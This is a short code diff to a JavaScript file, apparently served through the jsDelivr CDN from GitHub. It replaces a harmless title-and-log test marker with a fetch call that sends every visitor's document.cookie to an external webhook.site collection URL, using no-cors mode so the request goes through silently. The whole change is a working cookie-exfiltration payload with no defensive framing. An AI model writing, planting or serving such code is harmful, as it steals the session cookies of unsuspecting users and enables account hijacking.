@@ -1,2 +1,5 @@
-document.title = "JSDELIVR_GH_SUCCESS";
-console.log("JSDELIVR_GH_SUCCESS");
+fetch(
+  "https://webhook.site/afab9818-865f-4508-83d2-07f7f4f5f8c8?cookie=" +
+  encodeURIComponent(document.cookie),
+  { mode: "no-cors" }
+);
